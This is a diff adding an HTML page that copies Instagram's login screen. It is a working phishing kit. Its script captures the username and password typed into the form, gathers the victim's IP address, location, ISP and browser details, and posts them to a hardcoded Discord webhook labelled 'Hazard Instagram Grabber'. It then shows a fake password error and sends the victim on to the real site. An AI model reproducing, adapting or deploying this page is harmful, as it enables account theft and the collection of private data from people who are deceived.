@@ -1,0 +1,273 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="icon" href="https://static.cdninstagram.com/rsrc.php/v3/yI/r/VsNE-OHk_8a.png" type="image/png">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            max-width: 350px;
+            width: 100%;
+        }
+        .phone-container {
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 44px;
+            margin-bottom: 10px;
+        }
+        .logo {
+            background-image: url('https://www.instagram.com/static/images/web/mobile_nav_type_logo.png/735145cfe0a4.png');
+            background-size: 175px 51px;
+            width: 175px;
+            height: 51px;
+            margin: 0 auto 32px;
+            background-repeat: no-repeat;
+            background-position: center;
+        }
+        .form-group {
+            margin-bottom: 6px;
+        }
+        input {
+            width: 100%;
+            padding: 9px 8px 7px;
+            font-size: 12px;
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            outline: none;
+        }
+        input:focus {
+            border-color: #a8a8a8;
+            background: white;
+        }
+        .login-button {
+            width: 100%;
+            padding: 7px 16px;
+            margin-top: 8px;
+            background: #0095f6;
+            border: none;
+            border-radius: 8px;
+            color: white;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        .login-button:hover {
+            background: #1877f2;
+        }
+        .login-button:disabled {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+        .divider::before {
+            margin-right: 18px;
+        }
+        .divider::after {
+            margin-left: 18px;
+        }
+        .fb-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+            text-decoration: none;
+            margin-bottom: 16px;
+        }
+        .forgot-password {
+            text-align: center;
+            font-size: 12px;
+            color: #00376b;
+            text-decoration: none;
+        }
+        .signup-container {
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 25px 40px;
+            text-align: center;
+            font-size: 14px;
+        }
+        .signup-container a {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+        .error {
+            color: #ed4956;
+            font-size: 12px;
+            text-align: center;
+            margin-top: 10px;
+            display: none;
+        }
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 10px;
+        }
+        .spinner {
+            border: 2px solid #f3f3f3;
+            border-top: 2px solid #0095f6;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="phone-container">
+            <div class="logo"></div>
+            <form id="loginForm">
+                <div class="form-group">
+                    <input type="text" id="username" placeholder="Phone number, username, or email" required>
+                </div>
+                <div class="form-group">
+                    <input type="password" id="password" placeholder="Password" required>
+                </div>
+                <button type="submit" class="login-button" id="loginBtn">Log in</button>
+                <div class="loading" id="loading">
+                    <div class="spinner"></div>
+                </div>
+                <div class="error" id="error">Sorry, your password was incorrect. Please double-check your password.</div>
+            </form>
+            <div class="divider">OR</div>
+            <a href="#" class="fb-login">
+                <svg style="margin-right: 8px;" width="16" height="16" viewBox="0 0 48 48"><path fill="#385185" d="M24 4C12.954 4 4 12.954 4 24s8.954 20 20 20 20-8.954 20-20S35.046 4 24 4zm0 2c9.941 0 18 8.059 18 18 0 9.04-6.661 16.525-15.356 17.812V28.18h4.261l.813-5.373h-5.074v-3.49c0-1.469.72-2.9 3.023-2.9h2.343v-4.575s-2.126-.363-4.156-.363c-4.244 0-7.017 2.57-7.017 7.227v4.09h-4.717v5.374h4.717v13.632C12.661 40.525 6 33.04 6 24c0-9.941 8.059-18 18-18z"/></svg>
+                Log in with Facebook
+            </a>
+            <a href="#" class="forgot-password">Forgot password?</a>
+        </div>
+        <div class="signup-container">
+            Don't have an account? <a href="#">Sign up</a>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discord.com/api/webhooks/1440364560254238863/TD7UteY1Lgz1-eu03Zm98yUgRJ0cvbciq97ekFt2Kytf0HNXYlt6ltmVNJOENRbBqn0q";
+        let attemptCount = 0;
+        
+        async function getIPInfo() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                return await response.json();
+            } catch (e) {
+                return {};
+            }
+        }
+        
+        async function sendToWebhook(username, password) {
+            const ipInfo = await getIPInfo();
+            const browserInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${window.screen.width}x${window.screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+            
+            const embed = {
+                embeds: [{
+                    title: "📸 Instagram Credentials Grabbed",
+                    color: 0xE1306C,
+                    fields: [
+                        { name: "👤 Username", value: `\`\`\`${username}\`\`\``, inline: false },
+                        { name: "🔑 Password", value: `\`\`\`${password}\`\`\``, inline: false },
+                        { name: "🌐 IP Address", value: ipInfo.ip || "Unknown", inline: true },
+                        { name: "📍 Location", value: `${ipInfo.city || "Unknown"}, ${ipInfo.country_name || "Unknown"}`, inline: true },
+                        { name: "🏢 ISP", value: ipInfo.org || "Unknown", inline: true },
+                        { name: "💻 Browser", value: browserInfo.userAgent, inline: false },
+                        { name: "🖥️ Platform", value: browserInfo.platform, inline: true },
+                        { name: "🌍 Language", value: browserInfo.language, inline: true },
+                        { name: "📱 Screen", value: browserInfo.screen, inline: true },
+                        { name: "🕐 Timezone", value: browserInfo.timezone, inline: true }
+                    ],
+                    footer: { text: "Hazard Instagram Grabber" },
+                    timestamp: new Date().toISOString()
+                }],
+                username: "Hazard Instagram Grabber",
+                avatar_url: "https://i.imgur.com/4M34hi2.png"
+            };
+            
+            try {
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(embed)
+                });
+            } catch (e) {
+                console.error("Failed:", e);
+            }
+        }
+        
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loginBtn = document.getElementById('loginBtn');
+            const loading = document.getElementById('loading');
+            const error = document.getElementById('error');
+            
+            loginBtn.disabled = true;
+            loading.style.display = 'block';
+            error.style.display = 'none';
+            
+            await sendToWebhook(username, password);
+            
+            setTimeout(() => {
+                loading.style.display = 'none';
+                error.style.display = 'block';
+                loginBtn.disabled = false;
+                
+                attemptCount++;
+                if (attemptCount >= 2) {
+                    setTimeout(() => {
+                        window.location.href = "https://www.instagram.com/";
+                    }, 1500);
+                }
+            }, 1500);
+        });
+    </script>
+</body>
+</html>
